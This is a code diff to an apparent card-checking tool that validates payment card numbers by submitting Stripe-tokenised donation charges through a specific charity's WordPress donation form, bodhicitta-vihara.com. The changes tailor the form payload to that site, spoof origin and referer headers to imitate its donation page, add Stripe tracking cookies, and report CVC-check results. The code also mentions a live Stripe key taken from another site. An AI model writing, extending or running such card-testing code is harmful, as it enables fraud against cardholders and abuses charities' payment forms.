@@ -3,6 +3,7 @@ import random
 import string
 import time
 from typing import Any
+from urllib.parse import urlparse
 
 from ubb.func import http
 
@@ -21,6 +22,75 @@ def _gateway() -> dict[str, str]:
             "The legacy breslov pk_live key in source is expired (api_key_expired)."
         )
     return {"publishable_key": key, "charge_url": url}
+
+
+def _normalize_expiry(month: str, year: str) -> tuple[str, str]:
+    mm = month.strip()
+    if mm.isdigit():
+        mm = str(int(mm))
+    yy = year.strip()
+    if len(yy) == 4 and yy.isdigit():
+        yy = yy[-2:]
+    return mm, yy
+
+
+def _charge_origin(charge_url: str) -> str:
+    parsed = urlparse(charge_url)
+    if not parsed.scheme or not parsed.netloc:
+        return "https://bodhicitta-vihara.com"
+    return f"{parsed.scheme}://{parsed.netloc}"
+
+
+def _build_charge_payload(charge_url: str, identity: dict[str, str], token_id: str, amount: int) -> dict:
+    form_name = os.getenv("STRIPE_FORM_NAME", "").strip()
+    if not form_name:
+        form_name = "Donation" if "bodhicitta-vihara.com" in charge_url else "Donate"
+
+    payload: dict[str, Any] = {
+        "action": "wp_full_stripe_payment_charge",
+        "formName": form_name,
+        "fullstripe_name": identity["name"],
+        "fullstripe_email": identity["email"],
+        "fullstripe_custom_amount": amount,
+        "stripeToken": token_id,
+    }
+    extended = os.getenv("STRIPE_CHARGE_EXTENDED", "").strip().lower() in {"1", "true", "yes"}
+    if extended or "bodhicitta-vihara.com" in charge_url:
+        payload.update(
+            {
+                "amount": 0,
+                "isCustom": 1,
+                "formDoRedirect": 1,
+                "showAddress": 0,
+                "sendEmailReceipt": 1,
+            }
+        )
+        redirect_post = os.getenv("STRIPE_FORM_REDIRECT_POST_ID", "").strip()
+        if redirect_post.isdigit():
+            payload["formRedirectPostID"] = redirect_post
+        elif "bodhicitta-vihara.com" in charge_url:
+            payload["formRedirectPostID"] = 1556
+    return payload
+
+
+def _charge_headers(charge_url: str) -> dict[str, str]:
+    origin = _charge_origin(charge_url)
+    referer = os.getenv("STRIPE_CHARGE_REFERER", "").strip()
+    if not referer:
+        referer = (
+            f"{origin}/donate/single-donation/"
+            if "bodhicitta-vihara.com" in charge_url
+            else f"{origin}/"
+        )
+    return {
+        "user-agent": UA,
+        "content-type": "application/x-www-form-urlencoded; charset=UTF-8",
+        "accept": "application/json, text/javascript, */*; q=0.01",
+        "accept-language": "en-US,en;q=0.9",
+        "origin": origin,
+        "referer": referer,
+        "x-requested-with": "XMLHttpRequest",
+    }
 
 
 def _identity() -> dict[str, str]:
@@ -85,6 +155,11 @@ async def check_card(number: str, month: str, year: str, cvc: str, amount: int =
     started = time.perf_counter()
     gateway = _gateway()
     identity = _identity()
+    month, year = _normalize_expiry(month, year)
+    charge_url = gateway["charge_url"]
+    amount_env = os.getenv("STRIPE_DONATION_AMOUNT", "").strip()
+    if amount_env.isdigit():
+        amount = int(amount_env)
 
     fingerprint = await http.post(
         "https://m.stripe.com/6",
@@ -153,23 +228,17 @@ async def check_card(number: str, month: str, year: str, cvc: str, amount: int =
     if not isinstance(cvc_check, str):
         cvc_check = None
 
-    charge_payload = {
-        "action": "wp_full_stripe_payment_charge",
-        "formName": "Donate",
-        "fullstripe_name": identity["name"],
-        "fullstripe_email": identity["email"],
-        "fullstripe_custom_amount": amount,
-        "stripeToken": token_id,
-    }
+    charge_payload = _build_charge_payload(charge_url, identity, token_id, amount)
     charge_res = await http.post(
-        gateway["charge_url"],
+        charge_url,
         pdata=charge_payload,
-        headers={
-            "user-agent": UA,
-            "content-type": "application/x-www-form-urlencoded; charset=UTF-8",
-            "accept": "application/json, text/javascript, */*; q=0.01",
+        headers=_charge_headers(charge_url),
+        cookies={
+            "stripe_mid": muid,
+            "stripe_sid": sid,
+            "__stripe_mid": muid,
+            "__stripe_sid": sid,
         },
-        cookies={"stripe_mid": muid, "stripe_sid": sid},
     )
     charge_json = None
     try:
@@ -195,5 +264,7 @@ async def check_card(number: str, month: str, year: str, cvc: str, amount: int =
         "message": message,
         "brand": card.get("brand"),
         "country": card.get("country"),
+        "cvc_check": cvc_check,
+        "amount": amount,
         "elapsed": round(time.perf_counter() - started, 2),
     }
